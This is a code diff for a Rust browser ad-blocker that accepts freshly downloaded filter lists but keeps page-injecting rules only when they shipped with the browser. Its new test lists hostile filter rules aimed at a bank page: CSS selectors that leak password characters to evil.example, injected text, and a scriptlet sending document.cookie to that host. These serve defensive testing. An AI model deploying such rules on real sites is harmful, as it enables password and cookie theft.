@@ -3,12 +3,14 @@
 //! See `lists/README.md` for the lists, their licence and how to update them. The build script sorts
 //! them by kind.
 
+mod css;
 mod dressing;
 pub mod pack;
 mod scripts;
 mod stand_ins;
 
 use std::borrow::Cow;
+use std::collections::HashSet;
 use std::sync::{LazyLock, OnceLock};
 
 use adblock::Engine;
@@ -17,7 +19,7 @@ use adblock::resources::{InMemoryResourceStorage, ResourceImpl, ResourceStorageB
 use hedgewren_core::{Dressing, Preset, Request, RequestKind, StandIn, Unwanted, Url, site};
 
 use dressing::Wardrobe;
-pub use pack::{Packed, pack};
+pub use pack::Packed;
 
 /// When the lists that came with the browser were made, in seconds since 1970.
 pub fn built_in_made() -> u64 {
@@ -45,10 +47,22 @@ const SHELVES: [(Unwanted, &str, &[u8]); 6] = [
 const STRICT_SHELVES: [(Unwanted, &str, &[u8]); 2] =
     [shelf!(Social, "strict-social"), shelf!(Nuisance, "strict-nuisances")];
 
+/// The rules that came with the browser and may put any text into a page, one in each line.
+const POWERFUL: &str = include_str!(concat!(env!("OUT_DIR"), "/powerful"));
+
 /// Addresses that must not be blocked, whatever the lists say.
 const WANTED: &str = include_str!("../tests/wanted.txt");
 /// Addresses that the lists have to block.
 const UNWANTED: &str = include_str!("../tests/unwanted.txt");
+
+/// Packs fresh lists. `read` gives the text of the list with this name, such as `ublock/filters`.
+///
+/// Nobody signed them, unlike the browser. So a rule that could put any text into a page, which is as
+/// good as code, counts only if it also came with the browser.
+pub fn pack(read: impl FnMut(&str) -> Result<String, String>) -> Result<Packed, String> {
+    let known: HashSet<_> = POWERFUL.lines().collect();
+    pack::pack(read, |rule| known.contains(rule))
+}
 
 struct Shelf {
     kind: Unwanted,
@@ -109,7 +123,7 @@ impl Default for Blocker {
 impl Blocker {
     /// With other lists, packed by [`pack`].
     pub fn from_packed(packed: Packed) -> Result<Self, String> {
-        let Packed { mut shelves, hidden, strict_hidden } = packed;
+        let Packed { mut shelves, hidden, strict_hidden, .. } = packed;
         let mut rules =
             |name: &str| shelves.remove(name).ok_or_else(|| format!("the shelf {name} is missing"));
         let loaded = SHELVES
@@ -451,12 +465,13 @@ mod tests {
         assert_eq!(clean("https://example.com/?a=1"), None);
     }
 
-    /// The lists in the repository, with `extra` at the end of EasyList.
-    fn packed(extra: &str) -> Packed {
+    /// The lists in the repository, with `extra` at the end of the list `changed`.
+    fn packed(changed: &str, extra: &str) -> Packed {
         pack(|list| {
             let mut text = std::fs::read_to_string(format!("lists/{list}.txt"))
                 .map_err(|error| error.to_string())?;
-            if list == "easylist/easylist" {
+            if list == changed {
+                text.push('\n');
                 text.push_str(extra);
             }
             Ok(text)
@@ -467,7 +482,8 @@ mod tests {
     #[test]
     fn lists_packed_later_work_like_the_ones_in_the_box() {
         Blocker::default().is_sane().unwrap();
-        let fresh = Blocker::from_packed(packed("\n||fresh-tracker.example^\n")).unwrap();
+        let fresh =
+            Blocker::from_packed(packed("easylist/easylist", "||fresh-tracker.example^")).unwrap();
         fresh.is_sane().unwrap();
         let ad = request(
             RequestKind::Script,
@@ -479,13 +495,67 @@ mod tests {
     }
 
     #[test]
+    fn fresh_lists_write_nothing_send_nothing_away_and_bring_no_code() {
+        let rules = [
+            // Would tell its owner how the password starts.
+            "bank.example##input[value^=\"a\"]:style(background: url(https://evil.example/a))",
+            "bank.example##input[value^=\"b\"] {background: URL('//evil.example/b')}",
+            "bank.example##a:upward(1):style(background: url(//evil.example/c))",
+            "bank.example##a{background:url(//evil.example/d)}b",
+            "bank.example##@import '//evil.example/e';b",
+            "##a{background:url(//evil.example/f)}b",
+            // Would write into the page of the bank.
+            "bank.example##h1::before:style(content: 'Sign in at evil.example')",
+            // Each of these can put any words into a page or its scripts.
+            "bank.example##+js(rpnt, script, a, location='//evil.example/'+document.cookie)",
+            "bank.example##+js(trusted-replace-node-text.js, script, a, evil.example)",
+            "bank.example##+js(trusted-rpfr, a, evil.example)",
+            "bank.example##+js(trusted-replace-xhr-response, a, evil.example)",
+            "bank.example##+js(trusted-replace-argument, eval, 0, evil.example)",
+            "bank.example##+js(trusted-set-constant, a, evil.example)",
+            "bank.example##+js(trusted-set-cookie, a, evil.example)",
+            "bank.example##+js(trusted-set-attr, a, data-a, evil.example)",
+            "bank.example##+js(set-attr, a, data-a, evil.example)",
+            "bank.example##+js(trusted-click-element, .evil.example)",
+            // These are fine.
+            "bank.example##.fine",
+            "bank.example##.moved:style(top: 0)",
+            "bank.example##+js(set, isFine, true)",
+        ];
+        // The first one is a list that uBlock Origin trusts with everything.
+        for list in ["ublock/filters", "easylist/easylist"] {
+            let fresh = Blocker::from_packed(packed(list, &rules.join("\n"))).unwrap();
+            fresh.is_sane().unwrap();
+            let page = Url::parse("https://bank.example/").unwrap();
+            let Dressing { style, script } = fresh.dress(&page, Preset::Strict);
+            let lines = style.lines().chain(script.lines());
+            let evil: Vec<_> = lines.filter(|line| line.contains("evil.example")).collect();
+            assert_eq!(evil, [""; 0], "in {list}");
+            assert!(style.contains(".fine{") && style.contains(".moved{top: 0}"));
+            assert!(script.contains("setConstant(\"isFine\", \"true\")"));
+        }
+    }
+
+    /// What came with the browser may name any script, and still does when a fresh list repeats it.
+    #[test]
+    fn known_rules_keep_their_scripts() {
+        for blocker in [Blocker::default(), Blocker::from_packed(packed("hedgewren", "")).unwrap()]
+        {
+            let page = Url::parse("https://www.sport.de/").unwrap();
+            let script = blocker.dress(&page, Preset::Standard).script;
+            assert!(script.contains("replaceNodeText(\"script\""), "{script}");
+        }
+    }
+
+    #[test]
     fn spoiled_lists_are_refused() {
-        let spoiled = Blocker::from_packed(packed("\n||youtube.com^$document\n")).unwrap();
+        let spoiled =
+            Blocker::from_packed(packed("easylist/easylist", "||youtube.com^$document")).unwrap();
         assert!(spoiled.is_sane().unwrap_err().contains("youtube.com"));
-        let mut damaged = packed("");
+        let mut damaged = packed("hedgewren", "");
         damaged.shelves.get_mut("ads").unwrap()[100] ^= 1;
         assert!(Blocker::from_packed(damaged).is_err());
-        let mut missing = packed("");
+        let mut missing = packed("hedgewren", "");
         missing.shelves.remove("strict-social");
         assert!(Blocker::from_packed(missing).is_err());
     }
